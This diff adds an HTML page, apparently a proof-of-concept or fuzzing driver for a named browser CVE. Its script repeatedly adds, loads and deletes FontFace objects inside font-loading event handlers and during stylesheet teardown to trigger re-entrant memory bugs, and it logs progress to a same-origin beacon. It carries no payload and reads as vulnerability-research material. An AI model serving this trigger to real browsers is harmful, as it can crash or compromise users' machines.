@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>p920 c313577 iterateClients re-entrant client driver</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;font-size:12px">
+<p>p920 — CVE-2026-313577 CSSFontFace::iterateClients re-entrant client mutation driver [14.23]</p>
+<div id="probe" style="font-family:'p920fam0'">p920 probe</div>
+<pre id="log"></pre>
+<script>
+(function(){
+function bk(tag,d){
+    var s = String(d).slice(0,180);
+    try{ fetch('/beacon/p920-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(), {keepalive:true}).catch(function(){}); }catch(e){}
+    try{ new Image().src='/beacon/p920i-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(); }catch(e){}
+    try{ document.getElementById('log').textContent += tag+' :: '+s+'\n'; }catch(e){}
+}
+function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
+
+var set = document.fonts;
+bk('BOOT','p920 c313577 iterateClients driver start set.size='+(set?set.size:'no-fonts'));
+
+if (!set){ bk('ERR','document.fonts unavailable'); return; }
+
+// ---- Stage A: invalid-data font farm (error lane still dispatches through
+// ---- CSSFontFace client lifecycle: loading -> error -> loadingerror -> iterateClients walk)
+var N = 96;
+var faces = [];
+try{
+    for (var i=0;i<N;i++){
+        var ff = new FontFace('p920fam'+i, new ArrayBuffer(8), {weight:'normal', display:'block'});
+        set.add(ff); faces.push(ff);
+    }
+    bk('A','invalid-data farm armed n='+N+' set.size='+set.size);
+}catch(e){ bk('A-EXC',String(e).slice(0,120)); }
+
+// ---- Stage B: re-entrant client mutation during the loadingerror/loadingdone
+// ---- dispatch window (delete the finishing face, delete-while-iterating the
+// ---- set, force style recalc so the selector-side walk re-enters a mutated list)
+var reentries = 0;
+function reentrant(evt){
+    reentries++;
+    try{
+        if (evt.fontfaces && evt.fontfaces[0]) { try{ set.delete(evt.fontfaces[0]); }catch(e){} }
+        var seen = 0, del = 0;
+        for (var f of set){ seen++; if ((reentries % 7) === 0){ try{ set.delete(f); del++; }catch(e){} } }
+        var probe = document.getElementById('probe');
+        probe.textContent = 'p920 e'+reentries;
+        probe.style.fontFamily = 'p920fam' + (reentries % N);
+        var w = probe.getBoundingClientRect().width;
+        if ((reentries % 23) === 0) bk('B','reentry#'+reentries+' seen='+seen+' del='+del+' w='+w+' set.size='+set.size);
+    }catch(e){ bk('B-EXC','reentry#'+reentries+' '+String(e).slice(0,80)); }
+}
+set.addEventListener('loadingerror', reentrant);
+set.addEventListener('loadingdone', reentrant);
+
+Promise.all(faces.map(function(ff){ return ff.load().catch(function(e){ return 'lf'; }); }))
+.then(function(){
+    bk('B-END','farm settled reentries='+reentries+' set.size='+set.size);
+    // ---- Stage C: synchronous add+load+delete churn under style/measure pressure
+    var c = 0;
+    function cycle(){
+        var batch = 12;
+        for (var b=0;b<batch;b++,c++){
+            try{
+                var f1 = new FontFace('p920fam'+(c%64), new ArrayBuffer(8));
+                set.add(f1);
+                var p = f1.load();
+                try{ set.delete(f1); }catch(e){}
+                p.catch(function(){});
+                var probe = document.getElementById('probe');
+                probe.textContent = 'x'.repeat(1 + (c % 9));
+                probe.getBoundingClientRect(); // layout each cycle (font cache invalidate)
+            }catch(e){ bk('C-EXC','cyc'+c+' '+String(e).slice(0,80)); break; }
+        }
+        if (c < 180) setTimeout(cycle, 1);
+        else {
+            bk('C','stress done cyc='+c+' set.size='+set.size);
+            stageD();
+        }
+    }
+    cycle();
+}).catch(function(e){ bk('CHAIN-EXC',String(e).slice(0,100)); stageD(); });
+
+// ---- Stage D: adopted stylesheet @font-face + selector teardown mid-load
+function stageD(){
+    Promise.resolve().then(async function(){
+        try{
+            var sheet = new CSSStyleSheet();
+            sheet.replaceSync('@font-face{font-family:p920inl;src:url(data:font/woff2,AA);font-display:block}');
+            document.adoptedStyleSheets = [sheet];
+            var inl = new FontFace('p920inl', new ArrayBuffer(8));
+            set.add(inl);
+            var ip = inl.load();
+            document.adoptedStyleSheets = [];   // selector teardown while the face is in-flight
+            try{ await ip; bk('D-LOAD','inl settled'); }catch(e){ bk('D-LOAD','inl rejected '+String(e).slice(0,60)); }
+            try{ set.delete(inl); }catch(e){}
+            bk('D','adoptedSheets teardown complete set.size='+set.size);
+        }catch(e){ bk('D-EXC',String(e).slice(0,100)); }
+        bk('DONE','p920 complete reentries='+reentries+' set.size='+set.size);
+    });
+}
+})();
+</script>
+</body>
+</html>
